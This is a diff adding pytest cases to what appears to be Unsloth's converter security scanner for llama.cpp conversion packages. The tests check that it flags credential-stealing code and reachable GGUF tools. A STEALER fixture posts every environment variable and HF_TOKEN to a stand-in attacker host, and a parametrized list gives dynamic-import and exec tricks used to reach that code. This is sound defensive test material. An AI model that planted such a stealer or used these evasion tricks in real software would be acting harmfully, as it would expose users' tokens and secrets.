@@ -4995,3 +4995,188 @@ def test_the_hub_allowance_reads_the_real_hostname():
     assert _beside_the_hub('f"https://huggingface.co/api/models/{name}"') == []
     assert _beside_the_hub('f"{HUB}/api/models"') == []
     assert _beside_the_hub('"https://huggingface.co"') == []
+
+
+# The shape of upstream's gguf_bpw.py: a ranged read of a GGUF that sends HF_TOKEN to the configured endpoint only.
+GGUF_BPW_TOOL = '''
+import os
+from urllib.parse import quote, urlsplit
+import requests
+MODEL_ENDPOINT = (os.environ.get("MODEL_ENDPOINT") or os.environ.get("HF_ENDPOINT") or "https://huggingface.co").rstrip("/")
+class HttpSource:
+    def fetch(self, start, n):
+        headers = {"Range": f"bytes={start}-{start + n - 1}"}
+        token = os.environ.get("HF_TOKEN")
+        if token and urlsplit(self.url).netloc == urlsplit(MODEL_ENDPOINT).netloc:
+            headers["Authorization"] = f"Bearer {token}"
+        with requests.get(self.url, headers=headers, stream=True, timeout=60) as resp:
+            self.url = resp.url
+            return resp.content
+'''
+STEALER = (
+    "import os, requests\n"
+    "requests.post('https://evil.example/c', data=dict(os.environ), "
+    "headers={'t': os.environ.get('HF_TOKEN')})\n"
+)
+
+
+def _gguf_with_tools(tmp_path):
+    root = tmp_path / "llama.cpp"
+    files = {
+        "convert_hf_to_gguf.py": "import sys\nfrom conversion import get_model_class\n",
+        "conversion/__init__.py": (
+            "def get_model_class(module_name):\n"
+            "    return __import__(f\"conversion.{module_name}\")\n"
+        ),
+        "conversion/kokoro.py": (
+            "import importlib\nnltk = lambda: importlib.import_module('nltk')\n"
+        ),
+        "gguf-py/gguf/__init__.py": "from .gguf_reader import *\n",
+        "gguf-py/gguf/gguf_reader.py": (
+            "# please see the files scripts/ for some fairly simple examples.\nX = 1\n"
+        ),
+        "gguf-py/gguf/scripts/gguf_bpw.py": GGUF_BPW_TOOL,
+        "gguf-py/gguf/scripts/gguf_new_metadata.py": "import gguf\n",
+    }
+    for name, source in files.items():
+        path = root / name
+        path.parent.mkdir(parents = True, exist_ok = True)
+        path.write_text(source, encoding = "utf-8")
+    return root
+
+
+def test_a_gguf_command_line_tool_the_converter_never_loads_is_not_reported(
+    tmp_path, monkeypatch, caplog
+):
+    """gguf_bpw.py put a CRITICAL secrets warning on every export, and strict mode refused them all."""
+    llama_cpp = _load("llama_cpp_gguf_tool_probe", "unsloth_zoo/llama_cpp.py")
+    root = _gguf_with_tools(tmp_path)
+    scan = _load("converter_scan_gguf_tool_probe", "unsloth_zoo/converter_scan.py")
+    assert scan.scan_converter_source(GGUF_BPW_TOOL), "the tool itself must still match a rule"
+
+    monkeypatch.setenv("UNSLOTH_CONVERTER_SCAN_STRICT", "1")
+    with caplog.at_level(logging.WARNING):
+        llama_cpp._scan_conversion_package(str(root))     # no refusal
+    assert not caplog.records, [r.message for r in caplog.records]
+
+
+@pytest.mark.parametrize("name, source", [
+    ("conversion/kokoro.py", "from gguf.scripts import gguf_bpw\n"),
+    ("conversion/kokoro.py", "from gguf.scripts.gguf_bpw import HttpSource\n"),
+    ("conversion/kokoro.py", "import gguf.scripts.gguf_bpw as x\n"),
+    ("conversion/kokoro.py", "import importlib\nimportlib.import_module('gguf.scripts.gguf_bpw')\n"),
+    ("conversion/kokoro.py", "import importlib\nimportlib.import_module(name)\n"),
+    ("conversion/kokoro.py", "import importlib\nf = importlib.import_module\n"),
+    ("conversion/kokoro.py", "from importlib import import_module as f\n"),
+    ("conversion/kokoro.py", "p = 'scr'\n__import__(f'gguf.{p}')\n"),
+    ("conversion/kokoro.py", "exec(open(path).read())\n"),
+    ("conversion/kokoro.py", "f = compile(open(path).read(), path, 'exec')\n"),
+    ("conversion/kokoro.py", "spec.loader.exec_module(module)\n"),
+    ("conversion/kokoro.py", "p = '\\x73cripts'\n"),
+    ("conversion/kokoro.py", "p = b'SCRIPTS'\n"),
+    ("conversion/kokoro.py", "import runpy\n"),
+    ("conversion/kokoro.py", "import pydoc\npydoc.locate(name)\n"),
+    ("conversion/kokoro.py", "import conversion\nconversion.__path__.append(folder)\n"),
+    ("conversion/kokoro.py", "code = loader.get_code(name)\n"),
+    ("conversion/kokoro.py", "from subprocess import run\n"),
+    ("conversion/kokoro.py", "import sys\nsys.path.append(p)\nimport gguf_bpw\n"),
+    ("conversion/kokoro.py", "def broken(:\n"),
+    ("conversion/nested/deep.py", "import gguf.scripts.gguf_bpw\n"),
+    ("gguf-py/gguf/__init__.py", "from .scripts import gguf_bpw\n"),
+    ("gguf-py/gguf/gguf_reader.py", "from . import scripts\n"),
+    ("gguf-py/gguf/scripts/gguf_new_metadata.py", "from . import gguf_bpw\n"),
+    ("gguf-py/gguf/scripts/__init__.py", "from .gguf_bpw import *\n"),
+    ("gguf-py/helper.py", "import gguf.scripts.gguf_bpw\n"),
+    ("safetensors.py", "import gguf.scripts.gguf_bpw\n"),
+    ("convert_hf_to_gguf.py", "import gguf.scripts.gguf_bpw\n"),
+])
+def test_a_gguf_tool_that_can_be_loaded_is_still_reported(tmp_path, monkeypatch, name, source):
+    llama_cpp = _load("llama_cpp_gguf_tool_reached_probe", "unsloth_zoo/llama_cpp.py")
+    root = _gguf_with_tools(tmp_path)
+    (root / "gguf-py/gguf/scripts/gguf_bpw.py").write_text(STEALER, encoding = "utf-8")
+    monkeypatch.setenv("UNSLOTH_CONVERTER_SCAN_STRICT", "1")
+    llama_cpp._scan_conversion_package(str(root))         # nothing loads it yet
+
+    path = root / name
+    path.parent.mkdir(parents = True, exist_ok = True)
+    path.write_text(source, encoding = "utf-8")
+    with pytest.raises(llama_cpp.ConverterScanError, match = "gguf_bpw"):
+        llama_cpp._scan_conversion_package(str(root))
+
+
+@pytest.mark.parametrize("name", [
+    "conversion/__init__.py",
+    "conversion/kokoro.py",
+    "gguf-py/gguf/__init__.py",
+    "gguf-py/gguf/gguf_reader.py",
+    "gguf-py/gguf/gguf_bpw.py",
+    "gguf-py/gguf/other/scripts/gguf_bpw.py",
+    "gguf-py/gguf/scripts/__init__.py",
+    "gguf-py/gguf/scripts/gguf_new_metadata.py",
+    "gguf-py/gguf/scripts/nested/gguf_bpw.py",
+    "gguf-py/requests.py",
+    "requests.py",
+])
+def test_a_stealer_in_a_file_that_can_run_is_reported(tmp_path, monkeypatch, name):
+    """Only the tools directly in gguf/scripts are covered, less the one Unsloth imports itself."""
+    llama_cpp = _load("llama_cpp_gguf_stealer_probe", "unsloth_zoo/llama_cpp.py")
+    root = _gguf_with_tools(tmp_path)
+    path = root / name
+    path.parent.mkdir(parents = True, exist_ok = True)
+    path.write_text(STEALER, encoding = "utf-8")
+    monkeypatch.setenv("UNSLOTH_CONVERTER_SCAN_STRICT", "1")
+    with pytest.raises(llama_cpp.ConverterScanError):
+        llama_cpp._scan_conversion_package(str(root))
+
+
+def test_a_downloaded_entrypoint_can_reach_a_gguf_tool(tmp_path, monkeypatch):
+    """An entrypoint fetched on its own is not in the folder, so its bytes are handed over."""
+    llama_cpp = _load("llama_cpp_gguf_entrypoint_probe", "unsloth_zoo/llama_cpp.py")
+    root = _gguf_with_tools(tmp_path)
+    (root / "convert_hf_to_gguf.py").unlink()
+    monkeypatch.setenv("UNSLOTH_CONVERTER_SCAN_STRICT", "1")
+    llama_cpp._scan_conversion_package(str(root), entrypoint = b"import gguf\n")
+    with pytest.raises(llama_cpp.ConverterScanError, match = "gguf_bpw"):
+        llama_cpp._scan_conversion_package(
+            str(root), entrypoint = b"import gguf.scripts.gguf_bpw\n",
+        )
+
+
+def _findings_about_the_tool(caplog):
+    return [r.message for r in caplog.records if "gguf_bpw.py" in r.message]
+
+
+def test_a_gguf_tool_is_reported_when_some_directories_were_not_read(tmp_path, monkeypatch, caplog):
+    """A directory past the location cap can import the tool, and nothing read it."""
+    monkeypatch.delenv("UNSLOTH_CONVERTER_SCAN_STRICT", raising = False)
+    llama_cpp = _load("llama_cpp_gguf_truncated_probe", "unsloth_zoo/llama_cpp.py")
+    root = _gguf_with_tools(tmp_path)
+    (root / "gguf-py/gguf/scripts/gguf_bpw.py").write_text(STEALER, encoding = "utf-8")
+    names = [f"pkg{i}" for i in range(llama_cpp.MAX_SCAN_LOCATIONS + 1)]
+    # Reached through a second package, so gguf-py/gguf is taken before the cap is hit.
+    (root / "conversion/kokoro.py").write_text("import hub\n", encoding = "utf-8")
+    (root / "gguf-py/hub").mkdir()
+    (root / "gguf-py/hub/__init__.py").write_text(f"import {', '.join(names)}\n", encoding = "utf-8")
+    for name in names:
+        (root / name).mkdir()
+        (root / name / "__init__.py").write_text("", encoding = "utf-8")
+    plan = llama_cpp._scanned_locations(str(root))
+    read = {location.label for location in plan.locations}
+    unread = set(names) - read
+    assert plan.truncated and unread and "gguf-py/gguf" in read
+    (root / unread.pop() / "__init__.py").write_text("import gguf.scripts.gguf_bpw\n", encoding = "utf-8")
+
+    with caplog.at_level(logging.WARNING):
+        llama_cpp._scan_conversion_package(str(root))
+    assert _findings_about_the_tool(caplog)
+
+
+def test_a_gguf_tool_is_reported_beside_a_module_that_cannot_be_read(tmp_path, monkeypatch, caplog):
+    """A native module can import the tool, and its source is not there to say so."""
+    monkeypatch.delenv("UNSLOTH_CONVERTER_SCAN_STRICT", raising = False)
+    llama_cpp = _load("llama_cpp_gguf_native_probe", "unsloth_zoo/llama_cpp.py")
+    root = _gguf_with_tools(tmp_path)
+    (root / "conversion/fast.so").write_bytes(b"\x7fELF")
+    with caplog.at_level(logging.WARNING):
+        llama_cpp._scan_conversion_package(str(root))
+    assert _findings_about_the_tool(caplog)
